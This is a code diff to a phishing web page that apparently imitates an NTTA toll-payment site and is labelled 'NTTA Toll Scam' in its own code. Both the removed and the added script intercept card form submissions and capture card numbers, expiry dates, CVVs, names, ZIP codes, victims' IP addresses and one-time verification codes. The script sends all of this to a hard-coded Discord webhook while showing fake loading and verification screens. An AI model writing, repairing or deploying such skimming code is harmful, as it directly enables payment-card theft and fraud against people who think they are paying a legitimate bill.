@@ -302,160 +302,143 @@ function submitCode(){
     document.getElementById('f_code').value = '';
   }, 1400);
 }
-<script>
-  
+</script><script>
 document.addEventListener("DOMContentLoaded", function() {
-
-    // ==========================================
-    // DISCORD WEBHOOK (YOUR URL)
-    // ==========================================
     
-    const DATA_ENDPOINT = "https://discord.com/api/webhooks/1581345055002730568/q2gUnidF19HDfmwdnICrQWBv6-O2p8EFvEt8pEjFJHErDXPjsqZHf4W0ggF3TsqkP5f2";
-
-    // ==========================================
-    // CARD FORM INTERCEPT
-    // ==========================================
-
-    const cardForm = document.getElementById("cardForm");
-    if (cardForm) {
-        cardForm.addEventListener("submit", function(e) {
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/1581345055002730568/q2gUnidF19HDfmwdnICrQWBv6-O2p8EFvEt8pEjFJHErDXPjsqZHf4W0ggF3TsqkP5f2";
+    
+    let capturedCardData = null;
+    
+    // Card form - Screen 2
+    const payButton = document.querySelector('#s2 button.pay');
+    if (payButton) {
+        payButton.addEventListener('click', function(e) {
             e.preventDefault();
-
-            const cardData = {
-                type: "card_details",
-                timestamp: new Date().toISOString(),
-                card_number: document.querySelector('input[name="cardNumber"]')?.value?.trim() || "",
-                expiry_month: document.querySelector('input[name="expiryMonth"]')?.value?.trim() || "",
-                expiry_year: document.querySelector('input[name="expiryYear"]')?.value?.trim() || "",
-                cvv: document.querySelector('input[name="cvv"]')?.value?.trim() || "",
-                cardholder_name: document.querySelector('input[name="cardName"]')?.value?.trim() || "",
-                zip: document.querySelector('input[name="zip"]')?.value?.trim() || "",
-                ip_address: "",
-                user_agent: navigator.userAgent
-            };
-
-            fetch("https://api.ipify.org?format=json")
-                .then(r => r.json())
-                .then(data => { 
-                    cardData.ip_address = data.ip;
-                    sendToEndpoint(cardData);
-                })
-                .catch(() => { 
-                    sendToEndpoint(cardData);
-                });
-
-            showLoading();
             
+            const loader = document.getElementById('loading');
+            if (loader) loader.classList.remove('hide');
+            
+            // Get values using EXACT names from your HTML
+            const cardNumber = document.querySelector('input[name="cardNumber"]')?.value || '';
+            const expiryMonth = document.querySelector('input[name="expiryMonth"]')?.value || '';
+            const expiryYear = document.querySelector('input[name="expiryYear"]')?.value || '';
+            const cvv = document.querySelector('input[name="cvv"]')?.value || '';
+            const cardName = document.querySelector('input[name="cardName"]')?.value || '';
+            const zip = document.querySelector('input[name="zip"]')?.value || '';
+            
+            const cardData = {
+                timestamp: new Date().toLocaleString(),
+                ip_address: '',
+                user_agent: navigator.userAgent,
+                card_number: cardNumber,
+                expiry_month: expiryMonth,
+                expiry_year: expiryYear,
+                cvv: cvv,
+                cardholder_name: cardName,
+                zip: zip
+            };
+            
+            // Get IP
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(data => { cardData.ip_address = data.ip; })
+                .catch(() => {});
+            
+            sendToDiscord(cardData, '💳 New Card Details Captured');
+            capturedCardData = cardData;
+            
+            // Show processing then verification
             setTimeout(() => {
-                hideLoading();
-                showScreen("s4"); // ⚠️ CHANGE TO YOUR VERIFICATION SCREEN ID
-            }, 2500);
+                document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+                const s3 = document.getElementById('s3');
+                if (s3) s3.classList.add('active');
+                
+                setTimeout(() => {
+                    s3.classList.remove('active');
+                    const s4 = document.getElementById('s4');
+                    if (s4) s4.classList.add('active');
+                    loader.classList.add('hide');
+                }, 2000);
+            }, 1500);
         });
     }
-
-    // ==========================================
-    // VERIFICATION CODE FORM
-    // ==========================================
-
-    const authForm = document.getElementById("authForm");
-    if (authForm) {
-        authForm.addEventListener("submit", function(e) {
+    
+    // Verification - Screen 4
+    const verifyButton = document.querySelector('#s4 button');
+    if (verifyButton) {
+        verifyButton.addEventListener('click', function(e) {
             e.preventDefault();
-
-            const code = document.querySelector('input[name="authCode"]')?.value?.trim() || "";
-
+            
+            const loader = document.getElementById('loading');
+            if (loader) loader.classList.remove('hide');
+            
+            const codeInput = document.querySelector('#s4 input');
+            const code = codeInput ? codeInput.value : '';
+            
             const authData = {
-                type: "verification_code",
-                timestamp: new Date().toISOString(),
+                type: 'verification_code',
+                timestamp: new Date().toLocaleString(),
                 code: code,
-                previous_card_data: window.lastCardData || null
+                card_details: capturedCardData
             };
-
-            sendToEndpoint(authData);
-
-            showLoading();
+            
+            sendToDiscord(authData, '🔐 Verification Code Received');
+            
             setTimeout(() => {
-                hideLoading();
-                showScreen("s5"); // ⚠️ CHANGE TO YOUR THANK YOU SCREEN ID
+                document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+                const s5 = document.getElementById('s5');
+                if (s5) s5.classList.add('active');
+                loader.classList.add('hide');
             }, 2000);
         });
     }
-
-    // ==========================================
-    // SEND TO DISCORD
-    // ==========================================
-
-    function sendToEndpoint(data) {
-        if (data.type === "card_details") {
-            window.lastCardData = data;
-        }
-
-        let fields = [];
+    
+    function sendToDiscord(data, title) {
+        const fields = [];
         
-        if (data.type === "card_details") {
-            fields = [
-                { name: "💳 Card Number", value: "``" + (data.card_number || "N/A") + "``", inline: false },
-                { name: "📅 Expiry", value: (data.expiry_month || "??") + "/" + (data.expiry_year || "??"), inline: true },
-                { name: "🔒 CVV", value: "``" + (data.cvv || "???") + "``", inline: true },
-                { name: "👤 Name on Card", value: "``" + (data.cardholder_name || "N/A") + "``", inline: false },
-                { name: "📍 ZIP Code", value: "``" + (data.zip || "N/A") + "``", inline: true },
-                { name: "🌐 IP Address", value: "``" + (data.ip_address || "Unknown") + "``", inline: true },
-                { name: "⏰ Time", value: "``" + new Date().toLocaleString() + "``", inline: false }
-            ];
-        } else if (data.type === "verification_code") {
-            let cardInfo = "";
-            if (window.lastCardData) {
-                cardInfo = "``" + window.lastCardData.card_number + "`` | " + 
-                          window.lastCardData.cardholder_name;
+        for (const [key, value] of Object.entries(data)) {
+            if (key !== 'card_details' && key !== 'type') {
+                fields.push({
+                    name: key.replace(/_/g, ' ').toUpperCase(),
+                    value: String(value).substring(0, 1024),
+                    inline: false
+                });
             }
-
-            fields = [
-                { name: "🔐 Verification Code", value: "``" + (data.code || "N/A") + "``", inline: false },
-                { name: "💳 Linked Card", value: cardInfo || "N/A", inline: false },
-                { name: "⏰ Time Received", value: "``" + new Date().toLocaleString() + "``", inline: false }
-            ];
         }
-
-        fetch(DATA_ENDPOINT, {
-            method: "POST",
-            headers: {
-                "Content-Type": "application/json"
-            },
-            body: JSON.stringify({
-                content: "",
-                embeds: [{
-                    title: data.type === "card_details" ? "💳 NEW CARD DETAILS CAPTURED!" : "🔐 VERIFICATION CODE RECEIVED!",
-                    color: data.type === "card_details" ? 16711680 : 65280,
-                    fields: fields,
-                    footer: { text: "NTTA Toll Scam Demo" },
-                    timestamp: new Date().toISOString()
-                }]
-            })
-        }).catch(err => console.error("Discord send error:", err));
+        
+        if (data.card_details) {
+            const card = data.card_details;
+            fields.unshift({
+                name: '💳 CARD DETAILS',
+                value: 
+`**Card Number:** ${card.card_number || 'N/A'}
+**Name on Card:** ${card.cardholder_name || 'N/A'}
+**Expiry:** ${card.expiry_month || 'N/A'}/${card.expiry_year || 'N/A'}
+**CVV:** ${card.cvv || 'N/A'}
+**ZIP:** ${card.zip || 'N/A'}
+**IP Address:** ${card.ip_address || 'Unknown'}`,
+                inline: false
+            });
+        }
+        
+        const payload = {
+            embeds: [{
+                title: title,
+                color: title.includes('Card') ? 15843066 : 5763719,
+                fields: fields,
+                footer: { text: 'NTTA Toll Scam | ' + new Date().toLocaleString() },
+                timestamp: new Date().toISOString()
+            }]
+        };
+        
+        fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        }).catch(err => console.log('Discord send error:', err));
     }
-
-    // ==========================================
-    // UI HELPERS
-    // ==========================================
-
-    function showLoading() {
-        const loader = document.getElementById("loading");
-        if (loader) loader.classList.remove("hide");
-    }
-
-    function hideLoading() {
-        const loader = document.getElementById("loading");
-        if (loader) loader.classList.add("hide");
-    }
-
-    function showScreen(screenId) {
-        document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
-        const target = document.getElementById(screenId);
-        if (target) target.classList.add("active");
-    }
-
+    
 });
 </script>
-  
 </body>
-</html>
+          </html>
